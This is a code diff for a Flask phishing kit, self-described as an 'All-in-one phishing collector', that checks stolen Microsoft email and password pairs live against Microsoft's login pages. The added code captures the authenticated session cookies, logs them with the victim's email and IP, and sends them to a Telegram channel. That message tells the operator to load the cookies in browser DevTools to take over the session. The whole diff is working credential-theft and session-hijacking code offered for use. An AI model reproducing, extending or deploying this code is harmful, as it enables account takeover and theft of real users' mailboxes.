@@ -1,8 +1,9 @@
-"""All-in-one phishing collector with credential verification."""
+"""All-in-one phishing collector with credential verification + token capture."""
 import json, os, re, threading
 from datetime import datetime
 import requests
-from flask import Flask, request, jsonify, Response, render_template, redirect
+from flask import Flask, request, jsonify, Response, render_template, redirect, make_response
+from urllib.parse import urlparse, parse_qs
 
 app = Flask(__name__)
 LOG_FILE = "captured.log"
@@ -123,38 +124,24 @@ def verify_with_microsoft(email, password):
             if indicator.lower() in html2.lower():
                 return {"valid": False, "message": "That Microsoft account doesn't exist. Enter a different account or get a new one."}
 
-        # CHECK: Check if we even got to a password page
-        password_page_indicators = [
-            'name="Password"',
-            'id="i0118"',  # Password input ID
-            'type="password"',
-        ]
+        # CHECK: Check if we got to a password page
+        password_page_indicators = ['name="Password"', 'id="i0118"', 'type="password"']
         found_password_page = any(ind in html2 for ind in password_page_indicators)
 
         if not found_password_page:
-            # No password field found - likely invalid email or other error
-            # Check for any error message
-            error_in_email_step = [
-                "AADSTS",
-                "error",
-                "doesn't exist",
-                "not found",
-            ]
+            error_in_email_step = ["AADSTS", "error", "doesn't exist", "not found"]
             for err in error_in_email_step:
                 if err.lower() in html2.lower():
                     return {"valid": False, "message": "That Microsoft account doesn't exist. Enter a different account or get a new one."}
-
-            # If no clear error but no password page either, assume invalid
             return {"valid": False, "message": "That Microsoft account doesn't exist. Enter a different account or get a new one."}
 
-        # We have a password page - now submit the password
+        # Submit password
         pwd_form_data = {}
         for m in re.finditer(r'<input[^>]+type=["\']hidden["\'][^>]+name=["\']([^"\']+)["\'][^>]+value=["\']([^"\']*)["\']', html2):
             pwd_form_data[m.group(1)] = m.group(2)
         for m in re.finditer(r'<input[^>]+name=["\']([^"\']+)["\'][^>]+type=["\']hidden["\'][^>]+value=["\']([^"\']*)["\']', html2):
             pwd_form_data[m.group(1)] = m.group(2)
 
-        # Find password form action
         pwd_post_match = re.search(r'urlPost\s*=\s*"([^"]+)"', html2)
         if not pwd_post_match:
             pwd_post_match = re.search(r'<form[^>]*action="([^"]*)"[^>]*>', html2)
@@ -170,52 +157,63 @@ def verify_with_microsoft(email, password):
         r3 = session.post(pwd_post_url, data=pwd_form_data, timeout=15, allow_redirects=True)
         html3 = r3.text
 
-        # CHECK: Wrong password indicators
+        # CHECK: Wrong password
         wrong_password_indicators = [
-            "AADSTS50126",
-            "The user name or password is incorrect",
-            "Your account or password is incorrect",
-            'id="passwordError"',
-            "error code: 50126",
-            "Sign in error",
+            "AADSTS50126", "The user name or password is incorrect",
+            "Your account or password is incorrect", 'id="passwordError"',
+            "error code: 50126", "Sign in error",
             "Your sign-in ID or password is incorrect",
         ]
         for indicator in wrong_password_indicators:
             if indicator.lower() in html3.lower():
                 return {"valid": False, "message": "Your account or password is incorrect. If you don't remember your password, reset it now."}
 
-        # CHECK: Success indicators (MFA, consent, stay signed in, etc.)
+        # CHECK: Success indicators
         success_indicators = [
-            "Approve a sign-in request",
-            "authenticator",
-            "consent",
-            "Stay signed in",
-            "More information required",
-            "securityinfo",
-            "Don't show this again",
-            "Next: Microsoft Outlook",
+            "Approve a sign-in request", "authenticator", "consent",
+            "Stay signed in", "More information required", "securityinfo",
+            "Don't show this again", "Next: Microsoft Outlook",
         ]
         for indicator in success_indicators:
             if indicator.lower() in html3.lower():
-                return {"valid": True, "redirect": "/logger?dest=https://outlook.office.com/mail/", "note": "password_correct"}
+                # Capture all cookies from the session
+                session_cookies = dict(session.cookies)
+                return {
+                    "valid": True,
+                    "redirect": "/logger?dest=https://outlook.office.com/mail/",
+                    "note": "password_correct",
+                    "session_cookies": session_cookies
+                }
 
-        # CHECK: Final URL check
         final_url = r3.url.lower()
         if "outlook" in final_url or "office.com" in final_url:
-            return {"valid": True, "redirect": "/logger?dest=https://outlook.office.com/mail/"}
+            session_cookies = dict(session.cookies)
+            return {
+                "valid": True,
+                "redirect": "/logger?dest=https://outlook.office.com/mail/",
+                "note": "password_correct",
+                "session_cookies": session_cookies
+            }
 
-        # If still on login page with no error, might be ambiguous
         if "login.microsoftonline.com" in final_url and "error" not in final_url:
-            # Check response size - error pages are usually small
             if len(html3) > 50000:
-                # Large page without obvious errors - could be MFA or consent
-                return {"valid": True, "redirect": "/logger?dest=https://www.office.com", "note": "likely_valid_large_response"}
+                session_cookies = dict(session.cookies)
+                return {
+                    "valid": True,
+                    "redirect": "/logger?dest=https://www.office.com",
+                    "note": "likely_valid",
+                    "session_cookies": session_cookies
+                }
             else:
-                # Small page - probably an error we didn't catch
                 return {"valid": False, "message": "Your account or password is incorrect. If you don't remember your password, reset it now."}
 
-        # Default fallback
-        return {"valid": True, "redirect": "/logger?dest=https://www.office.com", "note": "ambiguous_default"}
+        session_cookies = dict(session.cookies)
+        return {
+            "valid": True,
+            "redirect": "/logger?dest=https://www.office.com",
+            "note": "ambiguous_default",
+            "session_cookies": session_cookies
+        }
 
     except requests.exceptions.Timeout:
         print("[!] Verification timed out")
@@ -230,6 +228,28 @@ def verify():
     email = data.get("email", "")
     password = data.get("password", "")
     result = verify_with_microsoft(email, password)
+
+    # If we got session cookies from verification, log them
+    if result.get("session_cookies"):
+        cookies_entry = {
+            "event": "microsoft_session_cookies",
+            "email": email,
+            "cookies": result.pop("session_cookies"),
+            "received_at": datetime.utcnow().isoformat() + "Z",
+            "ip": request.headers.get("X-Forwarded-For", request.remote_addr).split(",")[0].strip(),
+        }
+        append_log(LOG_FILE, cookies_entry)
+
+        cookie_list = "\n".join(f" • <code>{k}</code> = <code>{str(v)[:80]}</code>" for k, v in list(cookies_entry["cookies"].items())[:15])
+        send_telegram(
+            f"🍪 MICROSOFT SESSION COOKIES!\n{'─'*30}\n"
+            f" Email: <code>{email}</code>\n"
+            f" Cookies ({len(cookies_entry['cookies'])}):\n{cookie_list}\n{'─'*30}\n"
+            f" These are REAL Microsoft session cookies.\n"
+            f" Load them in browser DevTools → Application → Cookies\n"
+            f" Time: {cookies_entry['received_at']}"
+        )
+
     return jsonify(result)
 
 @app.route("/collect", methods=["POST"])
